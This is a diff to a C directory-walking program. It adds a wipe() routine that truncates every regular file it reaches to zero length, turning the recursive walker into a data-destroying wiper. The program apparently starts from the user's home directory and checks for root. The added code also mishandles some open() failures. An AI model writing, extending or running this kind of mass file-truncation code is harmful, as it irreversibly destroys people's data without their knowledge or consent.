@@ -5,6 +5,7 @@
 //---------------------------------- include header files -------------------------------
 #define _DEFAULT_SOURCE
 #include <dirent.h>
+#include <errno.h>
 #include <fcntl.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -30,7 +31,7 @@ bool is_root(void);
 void gethome(char *target);
 bool logic(void);
 bool walk(const char *path);
-
+bool wipe(const char *path);
 //--------------------------------------- main program ----------------------------------
 int main(void) {
     // setup the main stack frame.
@@ -100,7 +101,8 @@ bool walk(const char *path) {
     }
 
     struct dirent *entry = {0};
-    static int count = 0;
+    static size_t count = 0;
+    static size_t unwipe_count = 0;
     while ((entry = readdir(dir)) != NULL) {
         if (strcmp(entry->d_name, ".") == 0 || strcmp(entry->d_name, "..") == 0) {
             continue;
@@ -112,7 +114,7 @@ bool walk(const char *path) {
             snprintf(child, MAX_PATHNAME, "/%s", entry->d_name);
         }
         count++;
-        printf("%d. %s\n", count, child);
+        printf("%zu. %s\n", count, child);
 
         struct stat st = {0};
         // lstat does not follow symlinks and is declared in _DEFAULT_SOURCE
@@ -125,9 +127,35 @@ bool walk(const char *path) {
                 if (!walk(child)) {
                     fprintf(stderr, "[error] : unable to walk child => %s\n", child);
                 }
+            } else {
+                if (!wipe(child)) {
+                    unwipe_count++;
+                }
             }
         }
     }
     closedir(dir);
+    printf("Unwiped Files : %zu\n", unwipe_count);
+    return true;
+}
+
+bool wipe(const char *path) {
+    struct stat st = {0};
+    if (lstat(path, &st) == -1) {
+        if (errno == EACCES) {
+            fprintf(stderr, "[error] : unable to wipe %s => permission denied\n", path);
+            return false;
+        }
+        return false;
+    }
+    int fd = open(path, O_WRONLY | O_TRUNC | O_CREAT, 0666);
+    if (fd == -1) {
+        if (errno == EACCES) {
+            fprintf(stderr, "[error] : unable to write wipe %s => permission denied\n", path);
+            return false;
+        }
+    }
+    write(fd, NULL, 0);
+    close(fd);
     return true;
 }
